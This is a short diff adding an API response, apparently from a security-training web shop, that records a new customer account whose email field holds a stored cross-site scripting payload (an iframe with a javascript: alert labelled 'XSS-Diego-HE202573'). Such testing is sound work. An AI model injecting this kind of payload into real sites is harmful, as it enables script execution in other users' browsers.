@@ -1,0 +1,3 @@
+{"status":"success","data":{"username":"","role":"customer","deluxeToken":"","lastLoginIp":"0.0.0.0","profileImage":"/assets/public/images/uploads/default.svg","isActive":true,"id":25,"email":"<iframe src=\"javascript:alert(`XSS-Diego-HE202573`)\">","updatedAt":"2026-12-11T16:06:50.313Z","createdAt":"2026-12-11T16:06:50.313Z","deletedAt":null}}
+[HTTP 201]
+
